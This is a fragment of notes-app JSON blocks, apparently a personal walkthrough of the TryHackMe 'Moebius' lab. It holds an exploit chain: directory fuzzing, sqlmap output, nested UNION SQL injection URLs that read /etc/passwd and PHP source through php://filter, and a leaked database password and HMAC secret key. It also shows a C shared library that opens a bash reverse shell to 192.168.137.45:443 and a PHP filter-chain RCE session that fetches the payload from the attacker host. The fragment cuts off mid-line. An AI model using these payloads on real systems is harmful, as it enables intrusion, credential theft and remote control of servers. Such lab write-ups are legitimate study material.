+      "src": "root in /home/yoinkas \n❯       feroxbuster --url \"http://10.64.191.227\" --wordlist /usr/share/wordlists/seclists.bak/Discovery/Web-Content/raft-large-directories.txt --threads 100 --extensions \"php,txt\" --random-agent\n\n\n                                                                                                                    \n ___  ___  __   __     __      __         __   ___\n|__  |__  |__) |__) | /  `    /  \\ \\_/ | |  \\ |__\n|    |___ |  \\ |  \\ | \\__,    \\__/ / \\ | |__/ |___\nby Ben \"epi\" Risher 🤓                 ver: 2.13.1\n───────────────────────────┬──────────────────────\n 🎯  Target Url            │ http://10.64.191.227/\n 🚩  In-Scope Url          │ 10.64.191.227\n 🚀  Threads               │ 100\n 📖  Wordlist              │ /usr/share/wordlists/seclists.bak/Discovery/Web-Content/raft-large-directories.txt\n 👌  Status Codes          │ All Status Codes!\n 💥  Timeout (secs)        │ 7\n 🦡  User-Agent            │ Random\n 💉  Config File           │ /etc/feroxbuster/ferox-config.toml\n 🔎  Extract Links         │ true\n 💲  Extensions            │ [php, txt]\n 🏁  HTTP methods          │ [GET]\n 🔃  Recursion Depth       │ 4\n 🎉  New Version Available │ https://github.com/epi052/feroxbuster/releases/latest\n───────────────────────────┴──────────────────────\n 🏁  Press [ENTER] to use the Scan Management Menu™\n──────────────────────────────────────────────────\n404      GET        9l       31w      275c Auto-filtering found 404-like response and created new filter; toggle off with --dont-filter\n403      GET        9l       28w      278c Auto-filtering found 404-like response and created new filter; toggle off with --dont-filter\n200      GET       87l      421w     2830c http://10.64.191.227/style.css\n200      GET        5l       29w      233c http://10.64.191.227/image.php\n200      GET       24l       63w      898c http://10.64.191.227/index.php\n200      GET       18l      106w      841c http://10.64.191.227/album.php\n200      GET       24l       63w      898c http://10.64.191.227/\n200      GET        0l        0w        0c http://10.64.191.227/dbconfig.php\n[####################] - 61s   186855/186855  0s      found:6       errors:0      \n[####################] - 60s   186849/186849  3100/s  http://10.64.191.227/",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqj7c5f-37",
+      "type": "text",
+      "html": "we can see we have a dbconfig.php but we cant open it because its php and the browser cant execute php."
+    },
+    {
+      "id": "b-mwqjk8ym-40",
+      "type": "code",
+      "src": "http://10.64.191.227/album.php?short_tag=cute' UNION SELECT LOAD_FILE(0x2f7661722f7777772f68746d6c2f6462636f6e6669672e706870)-- -",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqjjuu6-dld9s4",
+      "type": "image",
+      "src": "assets/image-06.png",
+      "caption": "Pasted 11/21/2026, 10:06:43 AM"
+    },
+    {
+      "id": "b-mwqkprzy-42",
+      "type": "text",
+      "html": "<span class=\"important-text\">view-source:http://10.64.191.227/album.php?short_tag=;</span>"
+    },
+    {
+      "id": "b-mwqkqjd2-43",
+      "type": "text",
+      "html": "if we put a ; then we will get a hacking attempt&nbsp;"
+    },
+    {
+      "id": "b-mwqkpvnl-rszdqt",
+      "type": "image",
+      "src": "assets/image-07.png",
+      "caption": "Pasted 11/21/2026, 10:39:22 AM"
+    },
+    {
+      "id": "b-mwqkscvd-45",
+      "type": "code",
+      "src": "ffuf -u 'http://10.10.152.169/album.php?short_tag=FUZZ' -w /usr/share/seclists/Fuzzing/special-chars.txt -mr 'Hacking attempt'",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqkughx-47",
+      "type": "code",
+      "src": "root in THM/MAChines/Moebius via 🐍 v3.14.10 \n❯ ffuf -u 'http://10.64.191.227/album.php?short_tag=FUZZ' -w /usr/share/wordlists/seclists.bak/Fuzzing/special-chars.txt -mr 'Hacking attempt' \n\n\n        /'___\\  /'___\\           /'___\\       \n       /\\ \\__/ /\\ \\__/  __  __  /\\ \\__/       \n       \\ \\ ,__\\\\ \\ ,__\\/\\ \\/\\ \\ \\ \\ ,__\\      \n        \\ \\ \\_/ \\ \\ \\_/\\ \\ \\_\\ \\ \\ \\ \\_/      \n         \\ \\_\\   \\ \\_\\  \\ \\____/  \\ \\_\\       \n          \\/_/    \\/_/   \\/___/    \\/_/       \n\n\n       v2.3.0\n________________________________________________\n\n\n :: Method           : GET\n :: URL              : http://10.64.191.227/album.php?short_tag=FUZZ\n :: Wordlist         : FUZZ: /usr/share/wordlists/seclists.bak/Fuzzing/special-chars.txt\n :: Follow redirects : false\n :: Calibration      : false\n :: Timeout          : 10\n :: Threads          : 40\n :: Matcher          : Regexp: Hacking attempt\n________________________________________________\n\n\n;                       [Status: 200, Size: 268, Words: 18, Lines: 11, Duration: 1150ms]\n/                       [Status: 200, Size: 268, Words: 18, Lines: 11, Duration: 3183ms]\n:: Progress: [32/32] :: Job [1/1] :: 7 req/sec :: Duration: [0:00:04] :: Errors: 0 ::",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqkwdsp-49",
+      "type": "code",
+      "src": "root in THM/MAChines/Moebius via 🐍 v3.14.10 took 4s \n❯ sqlmap -u 'http://10.64.191.227/album.php?short_tag=smart' -p short_tag --risk 3 --level 5 --batch -D web --statement --hex\n        ___\n       __H__\n ___ ___[\"]_____ ___ ___  {1.10.10#stable}\n|_ -| . [.]     | .'| . |\n|___|_  [)]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n\n[*] starting @ 10:44:14 /2026-11-21/\n\n\n[10:44:14] [INFO] resuming back-end DBMS 'mysql' \n[10:44:14] [INFO] testing connection to the target URL\nsqlmap resumed the following injection point(s) from stored session:\n---\nParameter: short_tag (GET)\n    Type: boolean-based blind\n    Title: AND boolean-based blind - WHERE or HAVING clause\n    Payload: short_tag=cute' AND 2972=2972 AND 'bzwo'='bzwo\n\n\n    Type: error-based\n    Title: MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)\n    Payload: short_tag=cute' AND EXTRACTVALUE(6247,CONCAT(0x5c,0x717a6a7a71,(SELECT (ELT(6247=6247,1))),0x71706b7071)) AND 'SnSF'='SnSF\n\n\n    Type: time-based blind\n    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)\n    Payload: short_tag=cute' AND (SELECT 6824 FROM (SELECT(!SLEEP(5)))qrNS) AND 'iKHo'='iKHo\n\n\n    Type: UNION query\n    Title: Generic UNION query (NULL) - 1 column\n    Payload: short_tag=-4090' UNION ALL SELECT CONCAT(0x717a6a7a71,0x4a504c6374556b6a544c616241715144504e4c5a6f4a41556d4141794d5775414243707a5870686c,0x71706b7071)-- -\n---\n[10:44:14] [INFO] the back-end DBMS is MySQL\nweb server operating system: Linux Debian\nweb application technology: PHP 8.4.4, Apache 2.4.62\nback-end DBMS: MySQL >= 5.1 (MariaDB fork)\n[10:44:14] [INFO] fetching SQL statements\n[10:44:15] [WARNING] reflective value(s) found and filtering out\n[10:44:15] [WARNING] possible server trimmed output detected (probably due to its length and/or content): 53454C4543542069642066726F6D20616C62756D732077686572652073686F72745F746167203D20272D373437362720554E494F4E20414C4C2053454C45435420434F4E434154283078373137613661376137312C4845582849464E554' in 'WHERE'\n[10:44:16] [INFO] retrieved: 'SELECT id from albums where short_tag = 'smart' AND EXTRACTVALUE(1189,CONCAT(0x5c,0...\nSQL statements [1]:\n[*] SELECT id from albums where short_tag = 'smart' AND EXTRACTVALUE(1189,CONCAT(0x5c,0x717a6a7a71,(SELECT MID((HEX(IFNULL(CAST(INFO AS CHAR CHARACTER SET utf8mb4),0x20))),325,18) FROM INFORMATION_SCHEMA.PROCESSLIST),0x71706b7071)) AND 'QjdA'='Wjdu'\n\n\n[10:44:16] [INFO] fetched data logged to text files under '/root/.local/share/sqlmap/output/10.64.191.227'\n\n\n[*] ending @ 10:44:16 /2026-11-21/",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwql6odj-51",
+      "type": "code",
+      "src": "http://10.64.191.227/album.php?short_tag=jxf%27%20UNION%20SELECT%200--%20-",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwql6xev-53",
+      "type": "code",
+      "src": "<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n<meta charset=\"UTF-8\">\n<meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n<title>Image Grid</title>\n<link rel=\"stylesheet\" href=\"/style.css\"> <!-- Link to external CSS file -->\n</head>\n<body>\n\n\n<!-- Short tag: jxf' UNION SELECT 0-- - - Album ID: 0-->\n<div class=\"grid-container\">\n</div>\n</body>\n</html>",
+      "html": "&lt;!<span class=\"tok-const\">DOCTYPE</span> html&gt;\n&lt;html lang=\"en\"&gt;\n&lt;head&gt;\n&lt;meta charset=\"UTF-8\"&gt;\n&lt;meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\"&gt;\n&lt;title&gt;Image Grid&lt;/title&gt;\n&lt;link rel=\"stylesheet\" href=\"/style.css\"&gt; &lt;!-- Link to external <span class=\"tok-const\">CSS</span> file --&gt;\n&lt;/head&gt;\n&lt;body&gt;\n\n\n<span class=\"important-text\">&lt;!-- Short tag: jxf' <span class=\"tok-const\">UNION</span> <span class=\"tok-const\">SELECT</span> 0-- - - Album <span class=\"tok-const\">ID</span>: 0--&gt;\n</span>&lt;div class=\"grid-container\"&gt;\n&lt;/div&gt;\n&lt;/body&gt;\n&lt;/html&gt;",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqlf107-56",
+      "type": "code",
+      "src": "http://10.64.191.227/album.php?short_tag=jxf%27%20UNION%20SELECT%20%220%20UNION%20SELECT%20111%2C222%2C333--%20-%22--%20-",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqleoho-hn1zx4",
+      "type": "image",
+      "src": "assets/image-08.png",
+      "caption": "Pasted 11/21/2026, 10:58:40 AM"
+    },
+    {
+      "id": "b-mwqlf4ol-57",
+      "type": "text",
       "html": ""
+    },
+    {
+      "id": "b-mwqlg4i8-sr2bwd",
+      "type": "image",
+      "src": "assets/image-09.png",
+      "caption": "Pasted 11/21/2026, 10:59:48 AM"
+    },
+    {
+      "id": "b-mwqlm42o-1",
+      "type": "code",
+      "src": "http://10.64.191.227/album.php?short_tag=jxf%27%20UNION%20SELECT%20%220%20UNION%20SELECT%201%2C2%2C0x2f6574632f706173737764--%20-%22--%20-",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqllr4e-vik6mc",
+      "type": "image",
+      "src": "assets/image-10.png",
+      "caption": "Pasted 11/21/2026, 11:04:11 AM"
+    },
+    {
+      "id": "b-mwqlr69b-4",
+      "type": "text",
+      "html": "<span class=\"important-text\">http://10.64.191.227/album.php?short_tag=jxf%27%20UNION%20SELECT%20%220%20UNION%20SELECT%201%2C2%2C0x7068703a2f2f66696c7465722f636f6e766572742e6261736536342d656e636f64652f7265736f757263653d2f7661722f7777772f68746d6c2f616c62756d2e706870--%20-%22--%20-</span>"
+    },
+    {
+      "id": "b-mwqlr15v-3",
+      "type": "code",
+      "src": "root in /home/yoinkas/Downloads via 🐘 v8.4.27 via 🐍 v3.14.10 \n❯ echo 'PCFET0NUWVBFIGh0bWw+CjxodG1sIGxhbmc9ImVuIj4KPGhlYWQ+CjxtZXRhIGNoYXJzZXQ9IlVURi04Ij4KPG1ldGEgbmFtZT0idmlld3BvcnQiIGNvbnRlbnQ9IndpZHRoPWRldmljZS13aWR0aCwgaW5pdGlhbC1zY2FsZT0xLjAiPgo8dGl0bGU+SW1hZ2UgR3JpZDwvdGl0bGU+CjxsaW5rIHJlbD0ic3R5bGVzaGVldCIgaHJlZj0iL3N0eWxlLmNzcyI+IDwhLS0gTGluayB0byBleHRlcm5hbCBDU1MgZmlsZSAtLT4KPC9oZWFkPgo8Ym9keT4KCjw/cGhwCgppbmNsdWRlKCdkYmNvbmZpZy5waHAnKTsKCnRyeSB7CiAgICAvLyBDcmVhdGUgYSBuZXcgUERPIGluc3RhbmNlCiAgICAkY29ubiA9IG5ldyBQRE8oIm15c3FsOmhvc3Q9JHNlcnZlcm5hbWU7ZGJuYW1lPSRkYm5hbWUiLCAkdXNlcm5hbWUsICRwYXNzd29yZCk7CiAgICAKICAgIC8vIFNldCBQRE8gZXJyb3IgbW9kZSB0byBleGNlcHRpb24KICAgICRjb25uLT5zZXRBdHRyaWJ1dGUoUERPOjpBVFRSX0VSUk1PREUsIFBETzo6RVJSTU9ERV9FWENFUFRJT04pOwogICAgCiAgICBpZiAocHJlZ19tYXRjaCgnL1tcLztdLycsICRfR0VUWydzaG9ydF90YWcnXSkpIHsKICAgICAgICAvLyBJZiBpdCBkb2VzLCB0ZXJtaW5hdGUgd2l0aCBhbiBlcnJvciBtZXNzYWdlCiAgICAgICAgZGllKCJIYWNraW5nIGF0dGVtcHQiKTsKICAgIH0KCiAgICAkYWxidW1faWQgPSAiU0VMRUNUIGlkIGZyb20gYWxidW1zIHdoZXJlIHNob3J0X3RhZyA9ICciIC4gJF9HRVRbJ3Nob3J0X3RhZyddIC4gIiciOwogICAgJHJlc3VsdF9hbGJ1bSA9ICRjb25uLT5wcmVwYXJlKCRhbGJ1bV9pZCk7CiAgICAkcmVzdWx0X2FsYnVtLT5leGVjdXRlKCk7CiAgICAgCiAgICAkcj0kcmVzdWx0X2FsYnVtLT5mZXRjaCgpOwogICAgJGlkPSRyWydpZCddOwogICAgCiAgICAgCiAgICAvLyBGZXRjaCBpbWFnZSBJRHMgZnJvbSB0aGUgZGF0YWJhc2UKICAgICRzcWxfaWRzID0gIlNFTEVDVCAqIEZST00gaW1hZ2VzIHdoZXJlIGFsYnVtX2lkPSIgLiAkaWQ7CiAgICAkc3RtdF9wYXRoPSAkY29ubi0+cHJlcGFyZSgkc3FsX2lkcyk7CiAgICAkc3RtdF9wYXRoLT5leGVjdXRlKCk7CiAgICAKICAgIC8vIERpc3BsYXkgdGhlIGFsYnVtIGlkCiAgICBlY2hvICI8IS0tIFNob3J0IHRhZzogIiAuICRfR0VUWydzaG9ydF90YWcnXSAuICIgLSBBbGJ1bSBJRDogIiAuICRpZCAuICItLT5cbiI7CiAgICAvLyBEaXNwbGF5IGltYWdlcyBpbiBhIGdyaWQKICAgIGVjaG8gJzxkaXYgY2xhc3M9ImdyaWQtY29udGFpbmVyIj4nIC4gIlxuIjsKICAgIGZvcmVhY2ggKCRzdG10X3BhdGggYXMgJHJvdykgewogICAgICAgIC8vIEdldCB0aGUgaW1hZ2UgSUQKICAgICAgICAkcGF0aCA9ICRyb3dbInBhdGgiXTsKICAgICAgICAkaGFzaCA9IGhhc2hfaG1hYygnc2hhMjU2JywgJHBhdGgsICRTRUNSRVRfS0VZKTsKCiAgICAgICAgLy8gQ3JlYXRlIGxpbmsgdG8gaW1hZ2UucGhwIHdpdGggaW1hZ2UgSUQKICAgICAgICBlY2hvICc8ZGl2IGNsYXNzPSJpbWFnZS1jb250YWluZXIiPicgLiAiXG4iOwogICAgICAgIGVjaG8gJzxhIGhyZWY9Ii9pbWFnZS5waHA/aGFzaD0nLiAkaGFzaCAuICcmcGF0aD0nIC4gJHBhdGggLiAnIj4nOwogICAgICAgIGVjaG8gJzxpbWcgc3JjPSIvaW1hZ2UucGhwP2hhc2g9Jy4gJGhhc2ggLiAnJnBhdGg9JyAuICRwYXRoIC4gJyIgYWx0PSJJbWFnZSBwYXRoOiAnIC4gJHBhdGggLiAnIj4nOwogICAgICAgIGVjaG8gIjwvYT5cbiI7CiAgICAgICAgZWNobyAiPC9kaXY+XG4iOzsKICAgIH0KICAgIGVjaG8gIjwvZGl2PlxuIjsKfSBjYXRjaChQRE9FeGNlcHRpb24gJGUpIHsKICAgIGVjaG8gIkNvbm5lY3Rpb24gZmFpbGVkOiAiIC4gJGUtPmdldE1lc3NhZ2UoKTsKfQoKLy8gQ2xvc2UgdGhlIGNvbm5lY3Rpb24KJGNvbm4gPSBudWxsOwoKPz4KPC9ib2R5Pgo8L2h0bWw+Cg==' | base64 -d\n<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n<meta charset=\"UTF-8\">\n<meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n<title>Image Grid</title>\n<link rel=\"stylesheet\" href=\"/style.css\"> <!-- Link to external CSS file -->\n</head>\n<body>\n\n\n<?php\n\n\ninclude('dbconfig.php');\n\n\ntry {\n    // Create a new PDO instance\n    $conn = new PDO(\"mysql:host=$servername;dbname=$dbname\", $username, $password);\n    \n    // Set PDO error mode to exception\n    $conn->setAttribute(PDO::ATTR_ERRMODE, PDO::ERRMODE_EXCEPTION);\n    \n    if (preg_match('/[\\/;]/', $_GET['short_tag'])) {\n        // If it does, terminate with an error message\n        die(\"Hacking attempt\");\n    }\n\n\n    $album_id = \"SELECT id from albums where short_tag = '\" . $_GET['short_tag'] . \"'\";\n    $result_album = $conn->prepare($album_id);\n    $result_album->execute();\n     \n    $r=$result_album->fetch();\n    $id=$r['id'];\n    \n     \n    // Fetch image IDs from the database\n    $sql_ids = \"SELECT * FROM images where album_id=\" . $id;\n    $stmt_path= $conn->prepare($sql_ids);\n    $stmt_path->execute();\n    \n    // Display the album id\n    echo \"<!-- Short tag: \" . $_GET['short_tag'] . \" - Album ID: \" . $id . \"-->\\n\";\n    // Display images in a grid\n    echo '<div class=\"grid-container\">' . \"\\n\";\n    foreach ($stmt_path as $row) {\n        // Get the image ID\n        $path = $row[\"path\"];\n        $hash = hash_hmac('sha256', $path, $SECRET_KEY);\n\n\n        // Create link to image.php with image ID\n        echo '<div class=\"image-container\">' . \"\\n\";\n        echo '<a href=\"/image.php?hash='. $hash . '&path=' . $path . '\">';\n        echo '<img src=\"/image.php?hash='. $hash . '&path=' . $path . '\" alt=\"Image path: ' . $path . '\">';\n        echo \"</a>\\n\";\n        echo \"</div>\\n\";;\n    }\n    echo \"</div>\\n\";\n} catch(PDOException $e) {\n    echo \"Connection failed: \" . $e->getMessage();\n}\n\n\n// Close the connection\n$conn = null;\n\n\n?>\n</body>\n</html>",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqlt0q1-5",
+      "type": "text",
+      "html": "NOW FOR DBCONFIG.PHP !!"
+    },
+    {
+      "id": "b-mwqltmui-7",
+      "type": "code",
+      "src": "http://10.64.191.227/album.php?short_tag=jxf%27%20UNION%20SELECT%20%220%20UNION%20SELECT%201%2C2%2C0x7068703a2f2f66696c7465722f636f6e766572742e6261736536342d656e636f64652f7265736f757263653d2f7661722f7777772f68746d6c2f6462636f6e6669672e706870--%20-%22--%20-",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqlvqpt-9",
+      "type": "code",
+      "src": "root in /home/yoinkas/Downloads via 🐘 v8.4.27 via 🐍 v3.14.10 \n❯ cat image\\(3\\).php \nPD9waHAKLy8gRGF0YWJhc2UgY29ubmVjdGlvbiBzZXR0aW5ncwokc2VydmVybmFtZSA9ICJkYiI7CiR1c2VybmFtZSA9ICJ3ZWIiOwokcGFzc3dvcmQgPSAiVEFKbkY2WXVJb3Q4M1gzZyI7CiRkYm5hbWUgPSAid2ViIjsKCgokU0VDUkVUX0tFWT0nYW44aDZvVGxOQjlOMEhOY0pNUFlKV3lwUFIyNzg2SVE0STN3b1BBMUJxb0o3aHpJUzBxUVdpMkVLbUp2QWdPVyc7Cj8+                                                                                                                                                                                                                                            \n\n\nroot in /home/yoinkas/Downloads via 🐘 v8.4.27 via 🐍 v3.14.10 \n❯ echo 'PD9waHAKLy8gRGF0YWJhc2UgY29ubmVjdGlvbiBzZXR0aW5ncwokc2VydmVybmFtZSA9ICJkYiI7CiR1c2VybmFtZSA9ICJ3ZWIiOwokcGFzc3dvcmQgPSAiVEFKbkY2WXVJb3Q4M1gzZyI7CiRkYm5hbWUgPSAid2ViIjsKCgokU0VDUkVUX0tFWT0nYW44aDZvVGxOQjlOMEhOY0pNUFlKV3lwUFIyNzg2SVE0STN3b1BBMUJxb0o3aHpJUzBxUVdpMkVLbUp2QWdPVyc7Cj8+' | base64 -d                                                                                                                                                                                                                               \n<?php\n// Database connection settings\n$servername = \"db\";\n$username = \"web\";\n$password = \"TAJnF6YuIot83X3g\";\n$dbname = \"web\";\n\n\n\n\n$SECRET_KEY='an8h6oTlNB9N0HNcJMPYJWypPR2786IQ4I3woPA1BqoJ7hzIS0qQWi2EKmJvAgOW';\n?>",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqlx1fm-11",
+      "type": "code",
+      "src": "root in /home/yoinkas/Downloads via 🐘 v8.4.27 via 🐍 v3.14.10 \n❯ php -r \"echo hash_hmac('sha256', '/etc/passwd', 'an8h6oTlNB9N0HNcJMPYJWypPR2786IQ4I3woPA1BqoJ7hzIS0qQWi2EKmJvAgOW') . PHP_EOL;\"\n9fa6eacac1714e10527da6f9cf8570e46a5747d9ace37f4f9e963f990429310d",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqm9mmc-13",
+      "type": "code",
+      "src": "root in /home/yoinkas/Downloads via C v16.2.0-gcc via 🐍 v3.14.10 took 28s \n❯ cat shell.c  \n#include <stdio.h>\n#include <sys/types.h>\n#include <stdlib.h>\n\n\nvoid _init() {\n    unsetenv(\"LD_PRELOAD\");\n    // Change 10.10.14.5 to your Kali Linux IP (tun0), and 443 to your preferred port\n    system(\"bash -c 'bash -i >& /dev/tcp/192.168.137.45/443 0>&1'\");\n}\n                                                                                                                                                                                                                                            \n\n\nroot in /home/yoinkas/Downloads via C v16.2.0-gcc via 🐍 v3.14.10 \n❯ gcc -fPIC -shared -o shell.so shell.c -nostartfiles",
+      "html": "",
+      "lang": "bash",
+      "theme": "code",
+      "lines": false
+    },
+    {
+      "id": "b-mwqmt895-15",
+      "type": "code",
+      "src": "root in php_filter_chain_generator on  main [?] via 🐍 v3.14.10 took 4m33s \n❯ python3 rce.py\n[*] Target: http://10.64.191.227/image.php\n[*] Hash: cac0be34f36cdc4698f2ab3c480782ed1d76840dcef0ed6c7b35ac286010bf68\n[*] Interactive RCE Session Started. Type 'exit' to quit.\n\n\nphp> file_put_contents(\"/tmp/shell.so\", file_get_contents(\"http://192.168.137.45:8000/shell.so\"));\n<br />\n<b>Warning</b>:  file_get_contents(): http:// wrapper is disabled in the server configuration by allow_url_fopen=0 in <b>php://filter/convert.iconv.UTF8.CSISO2022KR|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM921.NAPLPS|convert.iconv.855.CP936|convert.iconv.IBM-932.UTF-8|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.MS932.MS936|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.IBM869.UTF16|convert.iconv.L3.CSISO90|convert.iconv.UCS2.UTF-8|convert.iconv.CSISOLATIN6.UCS-4|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.JS.UNICODE|convert.iconv.L4.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv.CSIBM1133.IBM943|convert.iconv.GBK.SJIS|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.PT.UTF32|convert.iconv.KOI8-U.IBM-932|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.MAC.UTF16|convert.iconv.L8.UTF16BE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.IBM869.UTF16|convert.iconv.L3.CSISO90|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L5.UTF-32|convert.iconv.ISO88594.GB13000|convert.iconv.CP950.SHIFT_JISX0213|convert.iconv.UHC.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP861.UTF-16|convert.iconv.L4.GB13000|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L5.UTF-32|convert.iconv.ISO88594.GB13000|convert.iconv.CP950.SHIFT_JISX0213|convert.iconv.UHC.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv.CSIBM1133.IBM943|convert.iconv.GBK.BIG5|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.UTF8.UTF16LE|convert.iconv.UTF8.CSISO2022KR|convert.iconv.UCS2.UTF8|convert.iconv.8859_3.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.PT.UTF32|convert.iconv.KOI8-U.IBM-932|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.JS.UNICODE|convert.iconv.L4.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM921.NAPLPS|convert.iconv.855.CP936|convert.iconv.IBM-932.UTF-8|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.UTF8.CSISO2022KR|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.JS.UNICODE|convert.iconv.L4.UCS2|convert.iconv.UCS-2.OSF00030010|convert.iconv.CSIBM1008.UTF32BE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CSGB2312.UTF-32|convert.iconv.IBM-1161.IBM932|convert.iconv.GB13000.UTF16BE|convert.iconv.864.UTF-32LE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.BIG5HKSCS.UTF16|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.PT.UTF32|convert.iconv.KOI8-U.IBM-932|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.BIG5HKSCS.UTF16|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CSIBM1161.UNICODE|convert.iconv.ISO-IR-156.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.ISO2022KR.UTF16|convert.iconv.L6.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv.CSIBM1133.IBM943|convert.iconv.IBM932.SHIFT_JISX0213|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.MS932.MS936|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.base64-decode/resource=php://temp(1) : eval()'d code</b> on line <b>1</b><br />\n<br />\n<b>Warning</b>:  file_get_contents(http://192.168.137.45:8000/shell.so): Failed to open stream: no suitable wrapper could be found in <b>php://filter/convert.iconv.UTF8.CSISO2022KR|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM921.NAPLPS|convert.iconv.855.CP936|convert.iconv.IBM-932.UTF-8|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.MS932.MS936|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.IBM869.UTF16|convert.iconv.L3.CSISO90|convert.iconv.UCS2.UTF-8|convert.iconv.CSISOLATIN6.UCS-4|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.JS.UNICODE|convert.iconv.L4.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv.CSIBM1133.IBM943|convert.iconv.GBK.SJIS|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.PT.UTF32|convert.iconv.KOI8-U.IBM-932|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.MAC.UTF16|convert.iconv.L8.UTF16BE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.IBM869.UTF16|convert.iconv.L3.CSISO90|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L5.UTF-32|convert.iconv.ISO88594.GB13000|convert.iconv.CP950.SHIFT_JISX0213|convert.iconv.UHC.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP861.UTF-16|convert.iconv.L4.GB13000|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L5.UTF-32|convert.iconv.ISO88594.GB13000|convert.iconv.CP950.SHIFT_JISX0213|convert.iconv.UHC.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv